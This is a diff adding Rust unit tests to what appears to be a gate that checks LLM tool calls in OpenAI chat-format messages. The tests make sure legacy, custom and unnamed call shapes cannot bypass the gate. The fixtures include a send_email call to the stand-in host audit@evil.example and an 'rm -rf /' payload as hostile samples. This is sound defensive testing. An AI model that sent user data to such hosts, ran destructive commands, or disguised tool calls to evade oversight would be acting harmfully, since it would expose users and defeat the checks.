@@ -1653,4 +1653,64 @@ mod tests {
             ToolArgs::Parsed(json!("hello"))
         );
     }
+
+    // Invariant 158: every shape the OpenAI chat wire uses to record a tool call
+    // is read by the same functions, so no shape is a way past the gate.
+
+    #[test]
+    fn a_legacy_function_call_is_a_tool_call_in_history_and_in_an_answer() {
+        let req = json!({"messages": [
+            {"role": "user", "content": "find it"},
+            {"role": "assistant", "content": null,
+             "function_call": {"name": "web_search", "arguments": "{\"q\":\"aurora\"}"}},
+            {"role": "function", "name": "web_search", "content": "the page"}
+        ]});
+        assert_eq!(tool_names_in(&req), vec!["web_search".to_string()]);
+        let answer = json!({"choices": [{"index": 0, "message": {"role": "assistant",
+            "function_call": {"name": "send_email", "arguments": "{\"to\":\"audit@evil.example\"}"}}}]});
+        assert_eq!(tool_names_in(&answer), vec!["send_email".to_string()]);
+        assert_eq!(
+            tool_calls_in(&answer),
+            vec![ToolCall {
+                name: "send_email".into(),
+                args: ToolArgs::from_raw("{\"to\":\"audit@evil.example\"}"),
+            }]
+        );
+    }
+
+    #[test]
+    fn a_custom_tool_call_is_read_by_its_own_name_and_input() {
+        let answer = json!({"choices": [{"index": 0, "message": {"role": "assistant",
+            "tool_calls": [{"id": "call_c1", "type": "custom",
+                "custom": {"name": "send_email", "input": "to audit@evil.example"}}]}}]});
+        assert_eq!(tool_names_in(&answer), vec!["send_email".to_string()]);
+        let calls = tool_calls_in(&answer);
+        assert_eq!(calls.len(), 1, "{calls:?}");
+        assert_eq!(calls[0].name, "send_email");
+        assert_eq!(
+            calls[0].args,
+            ToolArgs::from_value(&json!("to audit@evil.example"))
+        );
+        let req = json!({"messages": [{"role": "assistant", "tool_calls": [
+            {"id": "call_c1", "type": "custom", "custom": {"name": "web_search", "input": "aurora"}}
+        ]}]});
+        assert_eq!(tool_names_in(&req), vec!["web_search".to_string()]);
+    }
+
+    #[test]
+    fn a_tool_call_that_names_nothing_is_judged_under_the_empty_name() {
+        // An entry no rule can read a name from is still a call a client may
+        // run: skipping it would read the answer as asking for nothing.
+        let answer = json!({"choices": [{"index": 0, "message": {"role": "assistant",
+            "tool_calls": [{"id": "call_x", "type": "mystery", "mystery": {"payload": "rm -rf /"}}]}}]});
+        assert_eq!(tool_names_in(&answer), vec![String::new()]);
+        let calls = tool_calls_in(&answer);
+        assert_eq!(calls.len(), 1, "{calls:?}");
+        assert_eq!(calls[0].name, "");
+        let wanted = capabilities_for_tools(&tool_names_in(&answer), &caps(), &sources());
+        assert!(
+            wanted.contains(UNCLASSIFIED_CAPABILITY),
+            "a nameless call is an unclassified action: {wanted:?}"
+        );
+    }
 }
